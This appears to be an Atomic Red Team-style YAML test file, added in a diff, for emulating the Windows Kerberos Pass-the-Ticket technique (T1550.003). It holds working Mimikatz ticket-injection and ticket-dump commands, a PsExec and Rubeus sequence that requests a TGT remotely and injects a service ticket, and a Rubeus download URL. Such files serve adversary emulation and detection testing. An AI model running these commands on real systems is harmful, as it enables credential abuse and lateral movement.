@@ -1,0 +1,67 @@
+technique_id: T1550.003
+name: 'Use Alternate Authentication Material: Pass the Ticket'
+platform: windows
+tests:
+- name: Mimikatz Kerberos Ticket Attack
+  description: Similar to PTH, but attacking Kerberos
+  command: '"#{mimikatz_exe}" "kerberos::ptt #{ticket}"
+
+    '
+  cleanup: ''
+  input_arguments:
+    ticket:
+      description: Ticket file name usually format of 'id-username\@domain.kirbi'
+        (e.g. can be dumped by "sekurlsa::tickets /export" module)
+      type: string
+      default: null
+    mimikatz_exe:
+      description: Path of the Mimikatz binary
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\bin\x64\mimikatz.exe
+- name: Rubeus Kerberos Pass The Ticket
+  description: 'Requesting a TGT on a remote system and retrieving it locally before
+    requesting a service ticket with it. This is a Pass-The-Ticket attack because
+    the TGT is obtained on the remote system, then used from a different machine (local).
+
+    PsExec is used to execute commands on the remote system, and the "C$" admin share
+    is used to retrieve the TGT, so the current user must have admin rights remotely
+    and other PsExec prerequisites must be met.'
+  command: '& "PathToAtomicsFolder\..\ExternalPayloads\PsExec.exe" -accepteula \\#{target}
+    -w c:\ -c "PathToAtomicsFolder\..\ExternalPayloads\rubeus.exe" asktgt /user:#{user_name}
+    /password:#{password} /domain:#{domain} /outfile:ticket.kirbi
+
+    Set-Location "PathToAtomicsFolder\..\ExternalPayloads"
+
+    Move-Item -Force "\\#{target}\c$\ticket.kirbi" ticket.kirbi
+
+    Write-Host "Successfully retrieved TGT from ''#{target}'', now requesting a TGS
+    from local"
+
+    & "PathToAtomicsFolder\..\ExternalPayloads\rubeus.exe" asktgs /service:cifs/#{target}
+    /ticket:ticket.kirbi /ptt
+
+    Remove-Item "PathToAtomicsFolder\..\ExternalPayloads\ticket.kirbi"
+
+    & "PathToAtomicsFolder\..\ExternalPayloads\rubeus.exe" purge      '
+  cleanup: ''
+  input_arguments:
+    target:
+      description: Remote system to request the TGT from
+      type: string
+      default: localhost
+    user_name:
+      description: username associated with the ticket (privileged account not required)
+      type: string
+      default: Administrator
+    password:
+      description: password for user_name
+      type: string
+      default: Password
+    domain:
+      description: domain
+      type: string
+      default: $Env:USERDOMAIN
+    rubeus_url:
+      description: URL of Rubeus executable
+      type: url
+      default: https://github.com/morgansec/Rubeus/raw/de21c6607e9a07182a2d2eea20bb67a22d3fbf95/Rubeus/bin/Debug/Rubeus45.exe
